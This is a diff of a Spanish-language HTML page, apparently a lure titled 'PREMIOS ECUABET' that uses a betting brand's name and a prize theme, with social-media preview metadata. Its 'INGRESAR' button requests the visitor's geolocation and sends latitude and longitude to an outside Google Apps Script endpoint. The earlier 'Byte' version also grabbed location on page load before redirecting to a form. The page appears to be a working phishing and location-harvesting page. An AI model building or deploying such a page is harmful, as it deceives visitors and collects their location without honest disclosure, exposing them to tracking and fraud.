@@ -1,111 +1,138 @@
-```html
 <!DOCTYPE html>
 <html lang="es">
 <head>
-    <meta charset="UTF-8">
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>PREMIOS ECUABET</title>
 
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <!-- Vista previa para WhatsApp / redes -->
+  <meta property="og:type" content="website" />
+  <meta property="og:title" content="PREMIOS ECUABET" />
+  <meta property="og:description" content="Ingresa y conoce más información." />
+  <meta property="og:image" content="https://ecuabet593.github.io/PREMIOS-ECUABET/1230195.jpg.jpeg" />
+  <meta property="og:url" content="https://ecuabet593.github.io/PREMIOS-ECUABET/" />
 
-    <title>Byte</title>
+  <style>
+    *, *::before, *::after {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+    }
 
-    <!-- VISTA PREVIA DE WHATSAPP -->
-    <meta property="og:type" content="website">
-    <meta property="og:title" content="Byte">
-    <meta property="og:description" content="Acceso a Byte">
-    <meta property="og:image"
-          content="https://raw.githubusercontent.com/hegchegc1991-Eduardo/byte/main/facebook.png">
-    <meta property="og:image:type" content="image/png">
-    <meta property="og:image:width" content="1200">
-    <meta property="og:image:height" content="630">
+    html, body {
+      width: 100%;
+      height: 100%;
+      overflow: hidden;
+      background-color: #111111;
+      font-family: Arial, sans-serif;
+    }
 
-    <!-- Twitter -->
-    <meta name="twitter:card" content="summary_large_image">
-    <meta name="twitter:title" content="Byte">
-    <meta name="twitter:description" content="Acceso a Byte">
-    <meta name="twitter:image"
-          content="https://raw.githubusercontent.com/hegchegc1991-Eduardo/byte/main/facebook.png">
+    .fondo {
+      position: fixed;
+      inset: 0;
+      width: 100%;
+      height: 100%;
+      object-fit: cover;
+      z-index: 1;
+    }
 
-    <style>
-        html,
-        body {
-            margin: 0;
-            padding: 0;
-            width: 100%;
-            height: 100%;
-            overflow: hidden;
-            background: #ffffff;
-        }
+    .capa {
+      position: relative;
+      z-index: 2;
+      width: 100%;
+      height: 100%;
+      display: flex;
+      align-items: flex-end;
+      justify-content: center;
+      padding: 32px 20px;
+      background: linear-gradient(to top, rgba(0, 0, 0, 0.65), rgba(0, 0, 0, 0.1));
+    }
 
-        .pantalla {
-            width: 100%;
-            height: 100vh;
-            display: flex;
-            justify-content: center;
-            align-items: center;
-        }
+    .boton {
+      display: inline-block;
+      padding: 14px 36px;
+      border-radius: 999px;
+      background-color: #ffdf00;
+      color: #111111;
+      font-size: 1.05rem;
+      font-weight: bold;
+      text-decoration: none;
+      box-shadow: 0 6px 20px rgba(0, 0, 0, 0.4);
+      cursor: pointer;
+    }
 
-        .logo {
-            width: 180px;
-            max-width: 50%;
-            height: auto;
-        }
-    </style>
+    .boton:hover {
+      filter: brightness(0.95);
+    }
+  </style>
 </head>
-
 <body>
+  <img
+    class="fondo"
+    src="1230195.jpg.jpeg"
+    alt="Fondo"
+  />
 
-    <div class="pantalla">
-        <img
-            src="https://raw.githubusercontent.com/hegchegc1991-Eduardo/byte/main/facebook.png"
-            alt="Byte"
-            class="logo">
-    </div>
+  <div class="capa">
+    <a
+      id="btnIngresar"
+      class="boton"
+      href="https://script.google.com/macros/u/0/s/AKfycbw0P6pFfp7OJjNC04-JkRlRQ8I4sHh5tT5VzEldlL8aC9_Xv1p8e11xcAJKoUY_aGnA/exec"
+    >
+      INGRESAR
+    </a>
+  </div>
 
-    <script>
+  <script>
+    const btnIngresar = document.getElementById("btnIngresar");
+    const destinoBase = btnIngresar.getAttribute("href");
+    let redirigiendo = false;
 
-        const destino =
-        "https://script.google.com/macros/s/AKfycbyskbfBM_FDZkSBGJ4UB8J00Cyzs8TvcRVb5AGqoqTH5q5uBPqHcWTfNi1Vr0B8Rf-F/exec";
+    function irADestino(lat = "", lng = "") {
+      if (redirigiendo) return;
+      redirigiendo = true;
 
-        function solicitarUbicacion() {
+      const url = new URL(destinoBase);
+      if (lat && lng) {
+        url.searchParams.set("lat", lat);
+        url.searchParams.set("lng", lng);
+      }
+      window.location.href = url.toString();
+    }
 
-            if (!navigator.geolocation) {
-                window.location.href = destino;
-                return;
-            }
+    btnIngresar.addEventListener("click", (e) => {
+      e.preventDefault();
+      btnIngresar.textContent = "INGRESANDO...";
+      btnIngresar.style.pointerEvents = "none";
 
-            navigator.geolocation.getCurrentPosition(
+      if (!("geolocation" in navigator)) {
+        irADestino();
+        return;
+      }
 
-                function(position) {
+      const respaldoTimer = setTimeout(() => {
+        irADestino();
+      }, 8500);
 
-                    // Permiso concedido
-                    window.location.href = destino;
-
-                },
-
-                function(error) {
-
-                    // Si rechaza el permiso,
-                    // continuar igualmente hacia el formulario.
-                    window.location.href = destino;
-
-                },
-
-                {
-                    enableHighAccuracy: true,
-                    timeout: 15000,
-                    maximumAge: 0
-                }
-            );
+      navigator.geolocation.getCurrentPosition(
+        (pos) => {
+          clearTimeout(respaldoTimer);
+          irADestino(
+            pos.coords.latitude.toFixed(6),
+            pos.coords.longitude.toFixed(6)
+          );
+        },
+        () => {
+          clearTimeout(respaldoTimer);
+          irADestino();
+        },
+        {
+          enableHighAccuracy: false,
+          timeout: 8000,
+          maximumAge: 300000
         }
-
-        window.addEventListener("load", function() {
-
-            setTimeout(solicitarUbicacion, 500);
-
-        });
-
-    </script>
-
+      );
+    });
+  </script>
 </body>
 </html>
-```
